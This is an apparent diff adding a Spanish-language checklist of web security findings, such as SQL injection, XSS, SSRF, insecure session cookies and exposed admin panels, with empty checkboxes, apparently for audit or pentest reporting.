+- [ ]  Configuración de Flash permisiva (crossdomain.xml)
+- [ ]  Contraseñas almacenadas con hash MD5
+- [ ]  Contraseñas almacenadas en texto plano
+- [ ]  Contraseñas en claro en peticiones o respuestas
+- [ ]  Control de permisos ausente o insuficiente
+- [ ]  Cookie de sesión con Path demasiado amplio
+- [ ]  Cookie de sesión con SameSite=None
+- [ ]  Cookie de sesión sin atributo HttpOnly
+- [ ]  Cookie de sesión sin atributo Secure
+- [ ]  CORS mal configurado (Access-Control-Allow-Origin)
+- [ ]  Credenciales por defecto en la administración
+- [ ]  Cuenta de servicio con privilegios excesivos
+- [ ]  Denegación de servicio (DoS)
+- [ ]  Denegación de servicio por Slow HTTP
+- [ ]  Documentación de la API expuesta
+- [ ]  Documentos generados con datos arbitrarios
+- [ ]  Ejemplos de Apache Tomcat accesibles
+- [ ]  Endpoints de Spring Boot Actuator expuestos
+- [ ]  Enumeración de nombres cortos en IIS (carácter ~)
+- [ ]  Enumeración de usuarios válidos
+- [ ]  Envío de correos con contenido arbitrario
+- [ ]  Evasión del doble factor de autenticación (2FA)
+- [ ]  Evasión del mecanismo de autenticación
+- [ ]  Excepciones no controladas visibles
+- [ ]  Fallos de lógica de negocio en la API
+- [ ]  Falsificación de peticiones del lado del servidor (SSRF)
+- [ ]  Falsificación de peticiones en sitios cruzados (CSRF)
+- [ ]  Ficheros de documentación o de ejemplo accesibles
+- [ ]  Fijación de sesión (session fixation)
+- [ ]  Fuga de información
+- [ ]  Gestión de sesiones deficiente
+- [ ]  HTTP.sys vulnerable a MS15-034 (corrupción de memoria)
+- [ ]  Inclusión de ficheros locales (LFI)
+- [ ]  Información sensible almacenada en caché
+- [ ]  Información sensible en logs
+- [ ]  Información sensible guardada en el almacenamiento local del navegador
+- [ ]  Introspección de GraphQL habilitada
+- [ ]  Inyección CRLF
+- [ ]  Inyección de entidades externas XML (XXE)
+- [ ]  Inyección de objetos PHP (PHP Object Injection)
+- [ ]  Inyección HTML
+- [ ]  Inyección LDAP
+- [ ]  Inyección SQL
+- [ ]  Inyección XPath
+- [ ]  JWT firmado con secreto HMAC débil
+- [ ]  Listado de directorios habilitado
+- [ ]  Login sin protección contra fuerza bruta
+- [ ]  Metadatos expuestos en documentos
+- [ ]  Método HTTP OPTIONS habilitado
+- [ ]  Método HTTP TRACE habilitado
+- [ ]  OAuth con client_secret expuesto
+- [ ]  OAuth con grant_type password habilitado
+- [ ]  Página phpinfo() accesible públicamente
+- [ ]  Panel de administración expuesto
+- [ ]  Path traversal
+- [ ]  PHP con allow_url_fopen activado
+- [ ]  PHP sin open_basedir configurado
+- [ ]  Política de contraseñas débil
+- [ ]  Protocolo AJP de Apache expuesto
+- [ ]  Recordatorio de usuario o contraseña inseguro
+- [ ]  Recuperación de contraseña insegura
+- [ ]  Recursos externos cargados sin integridad (SRI)
+- [ ]  Redirección abierta (open redirect)
+- [ ]  Referencia directa insegura a objetos (IDOR)
+- [ ]  Registro de usuarios abierto
+- [ ]  Repositorio de código fuente expuesto
+- [ ]  Revelación de rutas completas del servidor
+- [ ]  Same-Site Scripting
+- [ ]  Sesiones no invalidadas tras cambiar la contraseña
+- [ ]  Sesiones sin caducidad
+- [ ]  Subida de ficheros arbitrarios no maliciosos
+- [ ]  Subida de ficheros maliciosos
+- [ ]  Suites de cifrado inseguras
+- [ ]  Token de sesión en la URL
+- [ ]  Tráfico HTTP sin cifrar
+- [ ]  __VIEWSTATE de ASP.NET sin cifrar
+- [ ]  wp-cron.php accesible (riesgo de DoS)
+- [ ]  xmlrpc.php de WordPress expuesto
+- [ ]  XSS almacenado (Cross-Site Scripting)
+- [ ]  XSS basado en DOM (Cross-Site Scripting)
+- [ ]  XSS reflejado (Cross-Site Scripting)
